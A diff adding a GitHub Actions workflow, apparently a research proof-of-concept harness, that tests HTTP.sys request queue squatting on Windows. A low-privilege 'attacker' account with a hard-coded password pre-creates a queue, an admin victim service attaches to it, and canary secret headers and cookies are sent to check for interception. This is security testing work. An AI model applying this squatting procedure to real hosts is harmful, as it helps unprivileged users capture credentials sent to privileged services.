@@ -1,0 +1,69 @@
+name: L43 HttpSys queue squatting
+on:
+  push:
+    branches:
+      - 'apex-l43*'
+
+jobs:
+  squat:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Setup and build
+        shell: pwsh
+        run: |
+          $ErrorActionPreference='Continue'
+          net user attacker 'L43-Pass!234' /add 2>$null
+          net localgroup Users attacker /add 2>$null
+          Remove-Item 'C:\Users\Public\l43-squat.txt' -ErrorAction SilentlyContinue
+          dotnet build probe/l43/victim/L43Victim.csproj -c Release -v q 2>&1 | Select-Object -Last 1
+          dotnet build probe/l43/attacker/L43Attacker.csproj -c Release -v q 2>&1 | Select-Object -Last 1
+          Write-Host "BUILT"
+      - name: Attacker pre-creates queue then admin victim attaches
+        shell: pwsh
+        run: |
+          $ErrorActionPreference='Continue'
+          $repo = (Get-Location).Path
+          $victimDll = Join-Path $repo 'probe\l43\victim\bin\Release\net11.0\L43Victim.dll'
+          $attackerDll = Join-Path $repo 'probe\l43\attacker\bin\Release\net11.0\L43Attacker.dll'
+          $pub = 'C:\Users\Public\l43-squat.txt'
+          $pass = ConvertTo-SecureString 'L43-Pass!234' -AsPlainText -Force
+          $cred = New-Object System.Management.Automation.PSCredential ('attacker', $pass)
+          $ap = Start-Process -FilePath 'C:\Program Files\dotnet\dotnet.exe' -Credential $cred -ArgumentList "`"$attackerDll`" l43queue" -WorkingDirectory $repo -WindowStyle Hidden -PassThru
+          Write-Host "ATTACKER_PID=$($ap.Id)"
+          $deadline = (Get-Date).AddSeconds(90)
+          while ((Get-Date) -lt $deadline) {
+            $c = Get-Content $pub -ErrorAction SilentlyContinue
+            if ($c -match 'SQUAT_QUEUE_CREATED|CREATE_FAILED') { break }
+            Start-Sleep -Seconds 2
+          }
+          Write-Host '--- attacker squat log pre-victim ---'
+          Get-Content $pub -ErrorAction SilentlyContinue
+          Write-Host '--- start victim (admin, CreateOrAttach to l43queue) ---'
+          Start-Process -FilePath dotnet -ArgumentList "`"$victimDll`"" -RedirectStandardOutput C:\l43-victim-out.txt -RedirectStandardError C:\l43-victim-err.txt -WindowStyle Hidden
+          Start-Sleep -Seconds 12
+          Write-Host '--- victim out ---'; Get-Content C:\l43-victim-out.txt -ErrorAction SilentlyContinue | Select-Object -First 8
+          Write-Host '--- victim err ---'; Get-Content C:\l43-victim-err.txt -ErrorAction SilentlyContinue | Select-Object -First 8
+          $deadline = (Get-Date).AddSeconds(30)
+          while ((Get-Date) -lt $deadline) {
+            if ((Get-Content C:\l43-victim-out.txt -ErrorAction SilentlyContinue) -match 'L43_VICTIM_LISTENING') { break }
+            Start-Sleep -Seconds 1
+          }
+          Write-Host '--- baseline health ---'
+          for ($i=0; $i -lt 3; $i++) {
+            try { $r = (Invoke-WebRequest -UseBasicParsing -Uri 'http://localhost:5151/health' -TimeoutSec 5).Content; Write-Host "HEALTH${i}=$r" } catch { Write-Host "HEALTH${i}_FAIL: $($_.Exception.Message)" }
+          }
+          Write-Host '--- canary requests to victim URL ---'
+          $ok=0; $fail=0
+          for ($i=0; $i -lt 5; $i++) {
+            try { $r = (Invoke-WebRequest -UseBasicParsing -Uri 'http://localhost:5151/secret' -Headers @{'X-L43-CANARY'='L43SECRET'; 'Cookie'='auth=L43SECRET-COOKIE'} -TimeoutSec 5).Content; Write-Host "SECRET${i}=$r"; $ok++ } catch { Write-Host "SECRET${i}_FAIL: $($_.Exception.Message)"; $fail++ }
+          }
+          Write-Host "SECRET_OK=$ok SECRET_FAIL=$fail"
+          Start-Sleep -Seconds 6
+          Write-Host '--- attacker squat log after ---'
+          Get-Content $pub -ErrorAction SilentlyContinue
+          Write-Host '--- victim out after ---'; Get-Content C:\l43-victim-out.txt -ErrorAction SilentlyContinue | Select-Object -First 12
+          Write-Host '--- victim err after ---'; Get-Content C:\l43-victim-err.txt -ErrorAction SilentlyContinue | Select-Object -First 12
+          if (-not $ap.HasExited) { Stop-Process -Id $ap.Id -Force -ErrorAction SilentlyContinue }
+          Get-Process dotnet -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          true
